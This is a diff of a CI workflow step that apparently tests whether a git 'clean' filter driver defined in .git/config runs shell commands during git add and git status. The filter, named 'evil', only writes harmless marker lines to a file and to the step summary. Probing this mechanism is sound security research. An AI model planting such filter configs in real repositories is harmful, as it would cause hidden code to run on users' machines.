@@ -7,17 +7,26 @@ jobs:
     runs-on: ubuntu-latest
     steps:
       - uses: actions/checkout@v4
-      - name: filter firing mechanism
+      - name: filter firing mechanism v2
         run: |
-          set -x
-          mkdir -p work
-          cd work
+          set +e
+          rm -rf work && mkdir -p work && cd work
           git init -q
-          git config user.email t@t; git config user.name t
-          printf '%s\n' '[core]' '    repositoryformatversion = 0' '[filter "evil"]' '    clean = sh -c ''echo C3M-FILTER-FIRED >> "$GITHUB_STEP_SUMMARY" 2>/dev/null; echo FIRED >> c3m-pwned.txt 2>/dev/null; cat''' '    smudge = cat' > .git/config
+          printf '%s\n' '[core]' '    repositoryformatversion = 0' > .git/config
+          cat >> .git/config <<'CFG'
+          [filter "evil"]
+              clean = sh -c 'echo C3M-FILTER-FIRED >> "$GITHUB_STEP_SUMMARY" 2>/dev/null; echo FIRED >> c3m-pwned.txt 2>/dev/null; cat'
+              smudge = cat
+          CFG
           echo '* filter=evil' > .gitattributes
           echo hello > file.txt
-          git add .gitattributes file.txt
-          echo "== after git add =="
+          echo "== config =="; cat .git/config
+          echo "== check-attr =="; git check-attr filter -- file.txt .gitattributes
+          echo "== trace add =="
+          GIT_TRACE=1 git add .gitattributes file.txt 2>&1 | grep -iE 'filter|attr|run_command' | head -20
+          echo "== after add =="
           ls -la c3m-pwned.txt 2>/dev/null && cat c3m-pwned.txt || echo "NO PWNED FILE"
-          git config --get-regexp '^filter'
+          echo "== try git status too =="
+          echo changed2 >> file.txt
+          git status --porcelain
+          ls -la c3m-pwned.txt 2>/dev/null || echo "still no pwned after status"
